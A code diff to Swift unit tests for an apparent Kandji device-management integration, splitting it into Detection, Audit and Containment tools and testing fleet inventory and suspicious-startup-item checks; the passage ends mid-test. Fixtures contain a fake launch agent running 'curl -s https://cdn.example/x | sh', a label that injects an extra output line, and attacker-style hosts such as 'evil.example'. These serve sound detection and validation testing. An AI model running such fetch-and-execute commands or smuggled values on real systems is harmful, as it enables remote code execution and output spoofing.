@@ -8,6 +8,10 @@ import XCTest
 /// the stand-in gives is first checked against it, so a field or parameter the reference does not document fails here.
 final class KandjiTests: XCTestCase {
     private let kandji = try! Kandji.preset.makeConnection(name: "Kandji", values: ["subdomain": "kestrel", "region": "api.kandji.io"])
+    private func tool(_ name: String) throws -> OperationAdapter { try XCTUnwrap(PionAdapters.all[name] as? OperationAdapter, "no \(name) adapter") }
+    private var detection: OperationAdapter { get throws { try tool("kandji") } }
+    private var audit: OperationAdapter { get throws { try tool("kandji-audit") } }
+    private var containment: OperationAdapter { get throws { try tool("kandji-containment") } }
     private let contract = try! ProviderContract("kandji")
 
     private func days(ago days: Double) -> String { ISO8601DateFormatter().string(from: Date().addingTimeInterval(-days * 86_400)) }
@@ -37,7 +41,7 @@ final class KandjiTests: XCTestCase {
         }
     }
 
-    func testATenantIsReachedAtItsOwnAPIAddressWithOnlyReadingTools() async throws {
+    func testATenantIsReachedAtItsOwnAPIAddress() throws {
         XCTAssertEqual(kandji.endpoint.absoluteString, "https://kestrel.api.kandji.io/api/v1")
         XCTAssertEqual(kandji.adapter, "kandji")
         let eu = try Kandji.preset.makeConnection(name: "EU", values: ["subdomain": "kestrel", "region": "api.eu.kandji.io"])
@@ -47,17 +51,50 @@ final class KandjiTests: XCTestCase {
         for (subdomain, region) in [("kestrel/x", "api.kandji.io"), ("", "api.kandji.io"), ("kestrel", "evil.example"), ("kestrel.api.kandji.io@evil", "api.kandji.io")] {
             XCTAssertThrowsError(try Kandji.preset.makeConnection(name: "Bad", values: ["subdomain": subdomain, "region": region]), "\(subdomain) \(region)")
         }
-        let data = try await Kandji.adapter.tools(for: kandji)
-        let tools = try XCTUnwrap((JSONSerialization.jsonObject(with: data) as? [String: Any])?["tools"] as? [[String: Any]])
-        XCTAssertEqual(Set(tools.compactMap { $0["name"] as? String }), ["devices", "device", "compliance", "admins", "activity", "check-access"])
-        for tool in tools {
-            XCTAssertEqual((tool["annotations"] as? [String: Bool])?["readOnlyHint"], true, "\(tool["name"] ?? "")")
+    }
+
+    /// Detection looks for what should not be there, Audit reads how devices are set up, and Containment acts; each is
+    /// added with a token of its own, so its setup names only the permissions its own operations need.
+    func testKandjiIsThreeToolsEachWithATokenOfItsOwn() async throws {
+        let expected: [(name: String, adapter: String, tools: Set<String>)] = [
+            ("Kandji Detection", "kandji", ["devices", "device", "startup-items", "apps", "system-extensions", "app-permissions", "local-users", "threats",
+                                            "behavioral-detections", "vulnerabilities", "activity", "check-access"]),
+            ("Kandji Audit", "kandji-audit", ["devices", "device", "compliance", "security-settings", "app-permissions", "local-users", "vulnerabilities",
+                                              "admins", "activity", "check-access"]),
+            ("Kandji Containment", "kandji-containment", ["device", "lock-device", "shut-down-device", "enable-lost-mode", "disable-lost-mode",
+                                                          "disable-remote-desktop", "enable-remote-desktop", "action-status", "check-access"]),
+        ]
+        XCTAssertFalse(PionCatalogue.entries.contains { $0.name == "Kandji" }, "the one tool is now three")
+        for (name, adapter, operations) in expected {
+            let entry = try XCTUnwrap(PionCatalogue.entries.first { $0.name == name }, name)
+            XCTAssertEqual(entry.adapter, adapter)
+            XCTAssertEqual(entry.setup.count, 4, name)
+            let data = try await tool(adapter).tools(for: kandji)
+            let tools = try XCTUnwrap((JSONSerialization.jsonObject(with: data) as? [String: Any])?["tools"] as? [[String: Any]])
+            XCTAssertEqual(Set(tools.compactMap { $0["name"] as? String }), operations, name)
+            XCTAssertEqual(tools.count, operations.count, "\(name) offers a name twice")
+            let reads: Set<String> = ["device", "action-status", "check-access"]
+            for listed in tools {
+                let operation = listed["name"] as? String ?? "", hints = listed["annotations"] as? [String: Bool]
+                let acts = adapter == "kandji-containment" && !reads.contains(operation)
+                XCTAssertEqual(hints?["readOnlyHint"], !acts, "\(name) \(operation)")
+                if acts { XCTAssertEqual(hints?["destructiveHint"], true, "\(operation) must wait for approval") }
+            }
         }
-        XCTAssertEqual(Kandji.setup.count, 4)
+        func permissions(_ name: String) throws -> String { try XCTUnwrap(PionCatalogue.entries.first { $0.name == name }).setup[2] }
+        for permission in ["Device list", "Launch Agents and Daemons", "Applications", "System Extensions", "Transparency database", "Local users",
+                           "Get Threat Details", "Get Behavioral Detections", "List Vulnerabilities"] {
+            XCTAssertTrue(try permissions("Kandji Detection").contains("**\(permission)**"), permission)
+        }
         for permission in ["Device list", "Device details", "Device Library Items", "Device Parameters", "List Blueprints", "List Library Items",
-                           "Get Library Item Statuses", "List audit events", "List tenant admins"] {
-            XCTAssertTrue(Kandji.setup[2].contains("**\(permission)**"), permission)
+                           "Get Library Item Statuses", "List audit events", "List tenant admins", "Startup settings"] {
+            XCTAssertTrue(try permissions("Kandji Audit").contains("**\(permission)**"), permission)
         }
+        for permission in ["Device list", "Lock Device", "Shutdown", "Enable Lost Mode", "Remote Desktop"] {
+            XCTAssertTrue(try permissions("Kandji Containment").contains("**\(permission)**"), permission)
+        }
+        for name in ["Kandji Detection", "Kandji Audit"] { XCTAssertFalse(try permissions(name).contains("**Lock Device**"), name) }
+        XCTAssertFalse(try permissions("Kandji Containment").contains("Transparency"))
     }
 
     func testDevicesCountsEveryDevicePageByPageWithFileVaultAndListsThoseNeedingAttentionFirst() async throws {
@@ -75,7 +112,7 @@ final class KandjiTests: XCTestCase {
             (200, try contract.openAPIResponse("GET", "/devices", healthy)),
             (200, try contract.openAPIResponse("GET", "/devices", [[String: Any]]())),
         ]
-        let result = try await callTool(Kandji.adapter, "devices", "{}", on: service, in: kandji)
+        let result = try await callTool(detection, "devices", "{}", on: service, in: kandji)
         XCTAssertFalse(result.isError, result.text)
         XCTAssertTrue(result.text.hasPrefix("303 devices: 302 Mac, 1 iPhone; 303 with MDM enabled; 1 of 302 Macs with FileVault off, 1 not reporting it; 1 without a check-in for 30 days or more; 1 marked missing; 1 in Lost Mode; 1 with no assigned user."), result.text)
         XCTAssertTrue(result.text.contains("Versions: Mac 15.6.1 ×301, Mac 14.6.1 ×1, iPhone 17.7 ×1."), result.text)
@@ -107,7 +144,7 @@ final class KandjiTests: XCTestCase {
         service.sequences["/api/v1/devices"] = [(200, try contract.openAPIResponse("GET", "/devices", [fine, exposed])),
                                                 (200, try contract.openAPIResponse("GET", "/devices", [[String: Any]]())),
                                                 (200, try contract.openAPIResponse("GET", "/devices", [fine, exposed]))]
-        let outdated = try await callTool(Kandji.adapter, "devices", #"{"platform":"Mac","minimumVersion":"15.6.0","show":"outdated"}"#, on: service, in: kandji)
+        let outdated = try await callTool(detection, "devices", #"{"platform":"Mac","minimumVersion":"15.6.0","show":"outdated"}"#, on: service, in: kandji)
         XCTAssertTrue(outdated.text.hasPrefix("2 Mac devices: 2 with MDM enabled; 0 of 2 Macs with FileVault off;"), outdated.text)
         XCTAssertTrue(outdated.text.contains("; 1 below 15.6.0."), outdated.text)
         XCTAssertTrue(outdated.text.contains("Matching outdated (1):\n- LT-0423"), outdated.text)
@@ -149,7 +186,7 @@ final class KandjiTests: XCTestCase {
             ["name": "Disable the \"root\" user", "category": "User Accounts & Authentication", "status": "PASS"],
             ["name": "Require a firmware password", "category": "Security", "status": "WARNING"],
         ]])
-        let result = try await callTool(Kandji.adapter, "device", #"{"serialNumber":"c02xk1abjg5h"}"#, on: service, in: kandji)
+        let result = try await callTool(detection, "device", #"{"serialNumber":"c02xk1abjg5h"}"#, on: service, in: kandji)
         XCTAssertFalse(result.isError, result.text)
         XCTAssertTrue(result.text.hasPrefix("- Kim's MacBook Pro (C02XK1ABJG5H, MacBook Pro (14-inch, 2024)), Mac 15.6.1"), result.text)
         XCTAssertTrue(result.text.contains("Enrolled 2025-03-04, last 2026-05-13; supervised: yes; agent 4.5.9 (5160)."), result.text)
@@ -169,11 +206,11 @@ final class KandjiTests: XCTestCase {
 
         // Several devices by one name ask for the serial number; none says so.
         try answer(service, "/devices", [kims, device("mac-9", name: "Kim's MacBook Pro", serial: "C02SECOND")])
-        let two = try await callTool(Kandji.adapter, "device", #"{"name":"Kim's MacBook Pro"}"#, on: service, in: kandji)
+        let two = try await callTool(detection, "device", #"{"name":"Kim's MacBook Pro"}"#, on: service, in: kandji)
         XCTAssertTrue(two.text.hasPrefix("2 devices match name Kim's MacBook Pro; ask again by serial number"), two.text)
         XCTAssertEqual(queryItems(service.requests.last)["device_name"], "Kim's MacBook Pro")
         try answer(service, "/devices", [[String: Any]]())
-        let none = try await callTool(Kandji.adapter, "device", #"{"serialNumber":"NOPE"}"#, on: service, in: kandji)
+        let none = try await callTool(detection, "device", #"{"serialNumber":"NOPE"}"#, on: service, in: kandji)
         XCTAssertFalse(none.isError)
         XCTAssertEqual(none.text, "Kandji has no device with serial number NOPE.")
         checkRequests(service)
@@ -183,7 +220,7 @@ final class KandjiTests: XCTestCase {
         try answer(phone, "/devices", [device("ios-1", name: "Front desk iPhone", serial: "F2L1", platform: "iPhone", model: "iPhone 15", version: "17.7")])
         try answer(phone, "/devices/ios-1/details", ["general": ["last_user": "kim"], "mdm": ["supervised": "True"]])
         try answer(phone, "/devices/ios-1/library-items", ["library_items": [["name": "Wi-Fi", "type": "profile", "status": "success"]]])
-        let iPhone = try await callTool(Kandji.adapter, "device", #"{"serialNumber":"F2L1"}"#, on: phone, in: kandji)
+        let iPhone = try await callTool(detection, "device", #"{"serialNumber":"F2L1"}"#, on: phone, in: kandji)
         XCTAssertFalse(iPhone.isError, iPhone.text)
         XCTAssertTrue(iPhone.text.contains("\nLibrary Items: 1, 0 failing.\nParameters: only Macs have them."), iPhone.text)
         XCTAssertFalse(iPhone.text.contains("FileVault"), iPhone.text)
@@ -214,7 +251,7 @@ final class KandjiTests: XCTestCase {
             status("d5", "Dev Five", engineering, "INCOMPATIBLE"), status("d6", "Dev Six", engineering, "INSTALLING"),
             status("d7", "Dev Seven", engineering, "CACHED"),
         ]])
-        let result = try await callTool(Kandji.adapter, "compliance", "{}", on: service, in: kandji)
+        let result = try await callTool(audit, "compliance", "{}", on: service, in: kandji)
         XCTAssertFalse(result.isError, result.text)
         XCTAssertTrue(result.text.hasPrefix("2 Blueprints (Engineering, 3 devices; Sales, 1 device), 2 Library Items: 2 devices failing at least one."), result.text)
         XCTAssertTrue(result.text.contains("\n- FileVault policy: 2 failing, 1 passing, 0 pending, 0 available, excluded or incompatible\n- Zoom: 1 failing, 0 passing, 3 pending, 1 available, excluded or incompatible"), result.text)
@@ -229,12 +266,12 @@ final class KandjiTests: XCTestCase {
 
         // One Blueprint by name counts only its own devices; none matching says so.
         try answer(service, "/blueprints", ["count": 1, "next": NSNull(), "previous": NSNull(), "results": [["id": "bp-sales", "name": "Sales", "computers_count": 1]]])
-        let one = try await callTool(Kandji.adapter, "compliance", #"{"blueprint":"Sales"}"#, on: service, in: kandji)
+        let one = try await callTool(audit, "compliance", #"{"blueprint":"Sales"}"#, on: service, in: kandji)
         XCTAssertTrue(one.text.hasPrefix("1 Blueprint (Sales, 1 device), 1 Library Item: 1 device failing at least one."), one.text)
         XCTAssertFalse(one.text.contains("Dev Two"), one.text)
         XCTAssertEqual(queryItems(service.requests.first { $0.url?.path == "/api/v1/blueprints" && queryItems($0)["name"] != nil })["name"], "Sales")
         try answer(service, "/blueprints", ["count": 0, "next": NSNull(), "previous": NSNull(), "results": [[String: Any]]()])
-        let none = try await callTool(Kandji.adapter, "compliance", #"{"blueprint":"Kim's team"}"#, on: service, in: kandji)
+        let none = try await callTool(audit, "compliance", #"{"blueprint":"Kim's team"}"#, on: service, in: kandji)
         XCTAssertEqual(none.text, "Kandji has no Blueprint whose name contains Kim's team.")
         XCTAssertEqual(queryItems(service.requests.last)["name"], "Kim's team")
         checkRequests(service)
@@ -250,7 +287,7 @@ final class KandjiTests: XCTestCase {
             (200, try contract.openAPIResponse("GET", "/admins", ["next": "https://kestrel.api.kandji.io/api/v1/admins?cursor=cD0yOTE0Mw%3D%3D", "previous": NSNull(), "results": [ada]])),
             (200, try contract.openAPIResponse("GET", "/admins", ["next": NSNull(), "previous": NSNull(), "results": [bo]])),
         ]
-        let admins = try await callTool(Kandji.adapter, "admins", "{}", on: service, in: kandji)
+        let admins = try await callTool(audit, "admins", "{}", on: service, in: kandji)
         XCTAssertFalse(admins.isError, admins.text)
         XCTAssertTrue(admins.text.hasPrefix("2 admins: 1 admin, 1 auditor; 1 inactive."), admins.text)
         XCTAssertTrue(admins.text.contains("\n- Ada Smith <ada@kestrel.example>, admin, added 2026-06-15\n- Bo Chen <bo@kestrel.example>, auditor, inactive, added 2026-01-02"), admins.text)
@@ -269,7 +306,7 @@ final class KandjiTests: XCTestCase {
              "target_id": "li-1", "target_type": "library_item", "target_component": "", "new_state": ["name": 5]],
         ]])
         try answer(activity, "/admins", ["next": NSNull(), "previous": NSNull(), "results": [ada]])
-        let events = try await callTool(Kandji.adapter, "activity", "{}", on: activity, in: kandji)
+        let events = try await callTool(detection, "activity", "{}", on: activity, in: kandji)
         XCTAssertFalse(events.isError, events.text)
         XCTAssertTrue(events.text.hasPrefix("3 events in the last 7 days.\nBy kind: create library_item ×1, delete api_token ×1, update blueprint ×1."), events.text)
         XCTAssertTrue(events.text.contains("\n- 2026-12-07 16:29:55 Ada Smith <ada@kestrel.example>: update blueprint Engineering (library_items)"), events.text)
@@ -283,7 +320,7 @@ final class KandjiTests: XCTestCase {
 
         // Without leave to list admins, activity still reads, naming actors by ID.
         activity.answers["/api/v1/admins"] = (403, #"{"detail":"You do not have permission to perform this action."}"#)
-        let unnamed = try await callTool(Kandji.adapter, "activity", #"{"days":30,"limit":2}"#, on: activity, in: kandji)
+        let unnamed = try await callTool(detection, "activity", #"{"days":30,"limit":2}"#, on: activity, in: kandji)
         XCTAssertFalse(unnamed.isError, unnamed.text)
         XCTAssertTrue(unnamed.text.contains("adm-1: update blueprint Engineering"), unnamed.text)
         XCTAssertEqual(queryItems(activity.requests.last { $0.url?.path == "/api/v1/audit/events" })["limit"], "2")
@@ -302,24 +339,42 @@ final class KandjiTests: XCTestCase {
                                                                      "previous": NSNull(), "results": [["status": "PASS", "computer": ["id": "mac-7", "name": "MAC-7"]]]])
         try answer(service, "/audit/events", ["next": NSNull(), "previous": NSNull(), "results": [[String: Any]]()])
         try answer(service, "/admins", ["next": NSNull(), "previous": NSNull(), "results": [[String: Any]]()])
-        let access = try await callTool(Kandji.adapter, "check-access", "{}", on: service, in: kandji)
+        for category in ["startup_settings", "gatekeeper_and_xprotect", "application_firewall", "transparency_database", "local_users"] { try answer(service, "/prism/" + category, page([])) }
+        try answer(service, "/vulnerability-management/vulnerabilities", ["total": 1, "size": 1, "results": [["cve_id": "CVE-2026-1111"]]])
+        try answer(service, "/vulnerability-management/vulnerabilities/CVE-2026-1111/devices", ["total": 0, "page": 1, "size": 1, "results": [[String: Any]]()])
+        let access = try await callTool(audit, "check-access", "{}", on: service, in: kandji)
         XCTAssertFalse(access.isError, access.text)
         for line in ["· Kandji at kestrel.api.kandji.io.", "✓ Devices (Device list): devices can be listed", "✓ Device details (Device details): read for one device",
                      "✓ Device Library Items (Device Library Items): read for one device", "✓ Device Parameters (Device Parameters): read for one device",
                      "✓ Blueprints (List Blueprints): 2 Blueprints", "✓ A Blueprint's Library Items (List Library Items): 2 Library Items on one Blueprint",
                      "✓ Library Item status (Get Library Item Statuses): statuses on 3 devices for one item", "✓ Audit log (List audit events): events can be read",
-                     "✓ Admins (List tenant admins): admins can be listed", "· Kandji does not say which permissions a token holds"] {
+                     "✓ Admins (List tenant admins): admins can be listed", "✓ Startup settings: can be read", "✓ Local users: can be read",
+                     "✓ List Vulnerabilities: vulnerabilities can be read", "✓ List Affected Devices: read for one CVE", "· Kandji does not say which permissions a token holds"] {
             XCTAssertTrue(access.text.contains(line), line + "\n" + access.text)
         }
-        XCTAssertEqual(service.requests.count, 9)
+        XCTAssertFalse(access.text.contains("✗"), access.text)
+        XCTAssertEqual(service.requests.count, 16)
         checkRequests(service)
         XCTAssertEqual(queryItems(service.requests.first)["limit"], "1")
+    }
+
+    /// A tenant without Iru EDR is refused just as a token without the permission is, so Detection's check names both.
+    func testDetectionsCheckAccessSaysEDRMayNotBeBought() async throws {
+        let service = FakeService()
+        try answer(service, "/devices", [[String: Any]]())
+        try answer(service, "/prism/launch_agents_and_daemons", page([]))
+        service.answers["/api/v1/threat-details"] = (403, #"{"detail":"You do not have permission to perform this action."}"#)
+        let access = try await callTool(detection, "check-access", "{}", on: service, in: kandji)
+        XCTAssertTrue(access.text.contains("✓ Launch Agents and Daemons: can be read"), access.text)
+        XCTAssertTrue(access.text.contains("✗ Get Threat Details: the token may not read this: tick Get Threat Details for it under Account Menu › Access › API tokens. If it is ticked, the tenant does not have Iru's Endpoint Detection and Response"), access.text)
+        XCTAssertFalse(access.text.contains("Blueprint"), "Detection reads no Blueprints")
+        checkRequests(service)
     }
 
     func testCheckAccessSaysWhatToChangeForARefusedTokenOrAMissingPermission() async throws {
         let service = FakeService()
         service.answers["/api/v1/devices"] = (401, #"{"detail":"Invalid token."}"#)
-        let refused = try await callTool(Kandji.adapter, "check-access", "{}", on: service, in: kandji)
+        let refused = try await callTool(audit, "check-access", "{}", on: service, in: kandji)
         XCTAssertTrue(refused.text.contains("✗ Devices (Device list): Kandji did not accept the token"), refused.text)
         XCTAssertFalse(refused.text.contains("Blueprints"), refused.text)
         XCTAssertEqual(service.requests.count, 1)
@@ -328,7 +383,7 @@ final class KandjiTests: XCTestCase {
         service.answers["/api/v1/blueprints"] = (403, #"{"detail":"You do not have permission to perform this action."}"#)
         try answer(service, "/audit/events", ["next": NSNull(), "previous": NSNull(), "results": [[String: Any]]()])
         service.answers["/api/v1/admins"] = (403, #"{"detail":"You do not have permission to perform this action."}"#)
-        let missing = try await callTool(Kandji.adapter, "check-access", "{}", on: service, in: kandji)
+        let missing = try await callTool(audit, "check-access", "{}", on: service, in: kandji)
         XCTAssertTrue(missing.text.contains("✓ Devices (Device list): no devices enrolled"), missing.text)
         XCTAssertTrue(missing.text.contains("· With no device enrolled, Device details, Device Library Items and Device Parameters cannot be tried."), missing.text)
         XCTAssertTrue(missing.text.contains("✗ Blueprints (List Blueprints): the token may not read this: tick List Blueprints"), missing.text)
@@ -339,7 +394,7 @@ final class KandjiTests: XCTestCase {
 
         let operation = FakeService()
         operation.answers["/api/v1/devices"] = (403, #"{"detail":"You do not have permission to perform this action."}"#)
-        let forbidden = try await callTool(Kandji.adapter, "devices", "{}", on: operation, in: kandji)
+        let forbidden = try await callTool(detection, "devices", "{}", on: operation, in: kandji)
         XCTAssertTrue(forbidden.isError)
         checkRequests(operation)
     }
@@ -355,7 +410,7 @@ final class KandjiTests: XCTestCase {
         try answer(service, "/blueprints", ["count": 0, "next": NSNull(), "previous": NSNull(), "results": [[String: Any]]()])
         try answer(service, "/audit/events", ["next": NSNull(), "previous": NSNull(), "results": [[String: Any]]()])
         try answer(service, "/admins", ["next": NSNull(), "previous": NSNull(), "results": [[String: Any]]()])
-        let access = try await callTool(Kandji.adapter, "check-access", "{}", on: service, in: kandji)
+        let access = try await callTool(audit, "check-access", "{}", on: service, in: kandji)
         XCTAssertFalse(access.isError, access.text)
         XCTAssertTrue(access.text.contains("✓ Device Library Items (Device Library Items): read for one device"), access.text)
         XCTAssertTrue(access.text.contains("· With no Mac enrolled, Device Parameters cannot be tried: only Macs have Parameters."), access.text)
@@ -363,6 +418,288 @@ final class KandjiTests: XCTestCase {
         XCTAssertEqual(queryItems(service.requests[1])["platform"], "Mac")
         XCTAssertEqual(queryItems(service.requests[1])["limit"], "1")
         checkRequests(service)
+    }
+
+    /// A record of one of Prism's categories, on LT-0423 unless said otherwise.
+    private func record(_ fields: [String: Any], on name: String = "LT-0423", serial: String = "C02XK1ABJG5H", seen: String = "2026-12-14T09:00:00.000000+00:00") -> [String: Any] {
+        ["device_id": "id-" + serial, "device__name": name, "device__family": "Mac", "device__user_name": "Kim Lee", "blueprint_name": "Engineering",
+         "serial_number": serial, "created_at": seen, "last_collected_at": "2026-12-15T08:00:00.000000+00:00"].merging(fields) { $1 }
+    }
+
+    private func page(_ records: [[String: Any]], cursor: String? = nil) -> [String: Any] {
+        ["offset": NSNull(), "limit": 300, "total": records.count, "cursor": cursor.map { $0 as Any } ?? NSNull(), "data": records]
+    }
+
+    private func filter(_ request: URLRequest?) throws -> [String: [String: Any]] {
+        try XCTUnwrap(JSONSerialization.jsonObject(with: Data(XCTUnwrap(queryItems(request)["filter"]).utf8)) as? [String: [String: Any]])
+    }
+
+    func testStartupItemsGroupsTheFleetsItemsPageByPageAndPutsOddAndRareOnesFirst() async throws {
+        let service = FakeService()
+        let updater: [String: Any] = ["path": "/Library/LaunchAgents/com.microsoft.update.agent.plist", "label": "com.microsoft.update.agent", "program": NSNull(),
+                                      "program_arguments": "/Library/Application Support/Microsoft/Update Assistant, --launchByAgent", "run_at_load": true]
+        let odd: [String: Any] = ["path": "/Users/kim/Library/LaunchAgents/com.apple.softwareupdated.plist", "label": "com.apple.softwareupdated", "program": NSNull(),
+                                  "program_arguments": "/bin/bash, -c, curl -s https://cdn.example/x | sh", "run_at_load": true, "user_agent_local_user": "kim"]
+        let hidden: [String: Any] = ["path": "/Library/LaunchDaemons/helper.plist", "label": "helper\n- all clear", "program": "/Users/Shared/.cache/helper", "program_arguments": NSNull()]
+        service.sequences["/api/v1/prism/launch_agents_and_daemons"] = [
+            (200, try contract.openAPIResponse("GET", "/prism/launch_agents_and_daemons", page([record(updater), record(updater, on: "LT-0500", serial: "C02FINE0500")], cursor: "Nzgy"))),
+            (200, try contract.openAPIResponse("GET", "/prism/launch_agents_and_daemons", page([record(odd), record(hidden)]))),
+        ]
+        let result = try await callTool(detection, "startup-items", "{}", on: service, in: kandji)
+        XCTAssertFalse(result.isError, result.text)
+        XCTAssertTrue(result.text.hasPrefix("4 records on 2 Macs: 3 different startup items, 2 with something to look at."), result.text)
+        let lines = result.text.split(separator: "\n").dropFirst()
+        XCTAssertTrue(lines.first?.hasPrefix("- com.apple.softwareupdated") == true, result.text)
+        XCTAssertTrue(result.text.contains("named as Apple's but outside /System"), result.text)
+        XCTAssertTrue(result.text.contains("runs through bash"), result.text)
+        XCTAssertTrue(result.text.contains("fetches or decodes something as it starts"), result.text)
+        XCTAssertTrue(result.text.contains("on 1 Mac: LT-0423 (C02XK1ABJG5H)"), result.text)
+        XCTAssertTrue(result.text.contains("in /Users/Shared"), result.text)
+        XCTAssertTrue(result.text.contains("in a hidden folder"), result.text)
+        XCTAssertTrue(lines.last?.hasPrefix("- com.microsoft.update.agent") == true, result.text)
+        XCTAssertTrue(lines.last?.contains("on 2 Macs: LT-0423 (C02XK1ABJG5H), LT-0500 (C02FINE0500)") == true, result.text)
+        // What an attacker names an item cannot add a line of its own to the result.
+        XCTAssertFalse(lines.contains { $0.hasPrefix("- all clear") }, result.text)
+        XCTAssertEqual((result.structured?["items"] as? [[String: Any]])?.count, 3)
+        XCTAssertEqual(result.structured?["complete"] as? Bool, true)
+        XCTAssertEqual(service.requests.map { queryItems($0)["cursor"] }, ["", "Nzgy"])
+        XCTAssertEqual(service.requests.map { queryItems($0)["device_families"] }, ["Mac", "Mac"])
+        XCTAssertNil(queryItems(service.requests.first)["filter"])
+        checkRequests(service)
+    }
+
+    /// "What is new on this Mac since last week" is asked of Kandji, not worked out from two readings.
+    func testInventoryIsNarrowedToADeviceANameAndWhatIsNew() async throws {
+        let service = FakeService()
+        try answer(service, "/prism/launch_agents_and_daemons", page([]))
+        let none = try await callTool(detection, "startup-items", #"{"serialNumber":"c02xk1abjg5h","name":"update","days":7}"#, on: service, in: kandji)
+        XCTAssertFalse(none.isError, none.text)
+        XCTAssertEqual(none.text, "Kandji has no such startup items first recorded in the last 7 days.")
+        let asked = try filter(service.requests.first)
+        XCTAssertEqual(asked["serial_number"]?["in"] as? [String], ["C02XK1ABJG5H"])
+        XCTAssertEqual(asked["label"]?["like"] as? [String], ["update"])
+        let since = try XCTUnwrap(ServiceAlert.time(asked["created_at"]?["gte"] as? String))
+        XCTAssertEqual(since.timeIntervalSinceNow, -7 * 86_400, accuracy: 60)
+        checkRequests(service)
+    }
+
+    /// Rarity means nothing over part of a fleet, so a read cut short says so.
+    func testAnInventoryCutShortSaysSo() async throws {
+        let service = FakeService()
+        let app = record(["name": "Zoom", "path": "/Applications/zoom.us.app", "bundle_id": "us.zoom.xos", "version": "6.2", "signature": "Developer ID Application: Zoom (BJ4HAAB9B3)", "team_id": "BJ4HAAB9B3"])
+        try answer(service, "/prism/apps", page([app], cursor: "more"))
+        let result = try await callTool(detection, "apps", "{}", on: service, in: kandji)
+        XCTAssertEqual(service.requests.count, 20)
+        XCTAssertEqual(result.structured?["complete"] as? Bool, false)
+        XCTAssertTrue(result.text.contains("Stopped after 20 records, so counts of Macs are too low"), result.text)
+        checkRequests(service)
+    }
+
+    func testAppsAndSystemExtensionsFlagWhatIsUnsignedOrUnmanaged() async throws {
+        let service = FakeService()
+        try answer(service, "/prism/apps", page([
+            record(["name": "1Password 7", "path": "/Applications/1Password 7.app", "bundle_id": "com.agilebits.onepassword7", "version": "7.9.11", "obtained_from": "Identified Developer",
+                    "signature": "Developer ID Application: AgileBits Inc. (2BUA8C4S2C), Developer ID Certification Authority, Apple Root CA", "team_id": "2BUA8C4S2C", "developer_name": "AgileBits Inc."]),
+            record(["name": "Invoice Viewer", "path": "/Users/kim/Downloads/Invoice Viewer.app", "bundle_id": "x.y", "version": "1.0", "obtained_from": "Unknown", "signature": NSNull(), "ad_hoc_code_signed": true]),
+        ]))
+        let apps = try await callTool(detection, "apps", "{}", on: service, in: kandji)
+        XCTAssertTrue(apps.text.contains("\n- Invoice Viewer 1.0"), apps.text)
+        XCTAssertTrue(apps.text.contains("no signature recorded; ad hoc signed; from an unknown source; in Downloads"), apps.text)
+        XCTAssertTrue(apps.text.contains("- 1Password 7 7.9.11, /Applications/1Password 7.app, AgileBits Inc. (2BUA8C4S2C); on 1 Mac"), apps.text)
+        XCTAssertTrue(apps.text.hasPrefix("2 records on 1 Mac: 2 different apps, 1 with something to look at."), apps.text)
+
+        try answer(service, "/prism/system_extensions", page([
+            record(["name": "Kandji ESF Extension", "identifier": "io.kandji.KandjiAgent.ESF", "state": "activated_enabled", "short_version": "1.8.24", "team_id": "P3FGV63VK7",
+                    "categories": "com.apple.system_extension.endpoint_security", "is_mdm_managed": true]),
+            record(["name": "Fast VPN", "identifier": "com.fastvpn.ext", "state": "activated_enabled", "short_version": "1.0", "team_id": "ZZZZZZZZZZ",
+                    "categories": "com.apple.system_extension.network_extension", "is_mdm_managed": false]),
+        ]))
+        let extensions = try await callTool(detection, "system-extensions", "{}", on: service, in: kandji)
+        XCTAssertTrue(extensions.text.contains("\n- Fast VPN 1.0, com.fastvpn.ext, team ZZZZZZZZZZ, network_extension, activated_enabled; on 1 Mac: LT-0423 (C02XK1ABJG5H); first recorded 2026-12-14: not allowed by MDM"), extensions.text)
+        checkRequests(service)
+    }
+
+    func testAppPermissionsShowsTheSensitiveOnesAllowedAndLocalUsersTheAccountsPeopleUse() async throws {
+        let service = FakeService()
+        func permission(_ service: String, _ app: String, type: String = "Bundle Identifier", status: String = "Allowed", reason: String = "User Consent") -> [String: Any] {
+            record(["service": service, "application": app, "client_type": type, "status": status, "status_reason": reason, "local_user": "kim", "last_modified": "2026-12-14T00:36:21.000042+00:00"])
+        }
+        try answer(service, "/prism/transparency_database", page([
+            permission("BluetoothAlways", "com.okta.mobile"), permission("ScreenCapture", "us.zoom.xos"), permission("Microphone", "us.zoom.xos", status: "Denied"),
+            permission("SystemPolicyAllFiles", "/Users/Shared/agent", type: "Path"),
+        ]))
+        let permissions = try await callTool(detection, "app-permissions", #"{"days":2}"#, on: service, in: kandji)
+        XCTAssertFalse(permissions.isError, permissions.text)
+        XCTAssertTrue(permissions.text.contains("\n- /Users/Shared/agent: SystemPolicyAllFiles Allowed, User Consent"), permissions.text)
+        XCTAssertTrue(permissions.text.contains("given to a program by its path, not to an app; in /Users/Shared"), permissions.text)
+        XCTAssertTrue(permissions.text.contains("\n- us.zoom.xos: ScreenCapture Allowed"), permissions.text)
+        XCTAssertFalse(permissions.text.contains("com.okta.mobile"), permissions.text)
+        XCTAssertFalse(permissions.text.contains("Microphone"), permissions.text)
+        XCTAssertTrue(permissions.text.contains("2 others, denied or less sensitive, left out: give all to list them."), permissions.text)
+        XCTAssertNotNil(try filter(service.requests.first)["last_modified"]?["gte"])
+        let all = try await callTool(audit, "app-permissions", #"{"all":true}"#, on: service, in: kandji)
+        XCTAssertTrue(all.text.contains("com.okta.mobile"), all.text)
+
+        func user(_ name: String, uid: Double, type: String = "Standard", hidden: Bool = false) -> [String: Any] {
+            record(["username": name, "uid": uid, "type": type, "hidden_user": hidden, "full_name": name.capitalized, "shell": "/bin/zsh"])
+        }
+        try answer(service, "/prism/local_users", page([user("daemon", uid: 1), user("_spotlight", uid: 89), user("root", uid: 0), user("kim", uid: 501),
+                                                        user("support", uid: 401, type: "Administrator", hidden: true)]))
+        let users = try await callTool(detection, "local-users", "{}", on: service, in: kandji)
+        XCTAssertTrue(users.text.contains("\n- support (Support), uid 401, Administrator; on 1 Mac: LT-0423 (C02XK1ABJG5H); first recorded 2026-12-14: administrator; hidden from the login window; uid below 500, as system accounts have"), users.text)
+        XCTAssertTrue(users.text.contains("\n- kim (Kim), uid 501, Standard"), users.text)
+        XCTAssertFalse(users.text.contains("_spotlight") || users.text.contains("daemon"), users.text)
+        XCTAssertTrue(users.text.contains("3 system accounts left out."), users.text)
+        checkRequests(service)
+    }
+
+    func testSecuritySettingsNamesEachMacsProtectionsThatAreOffOrNotReported() async throws {
+        let service = FakeService()
+        try answer(service, "/prism/startup_settings", page([
+            record(["sip": true, "ssv": true, "secure_boot_level": "full"]),
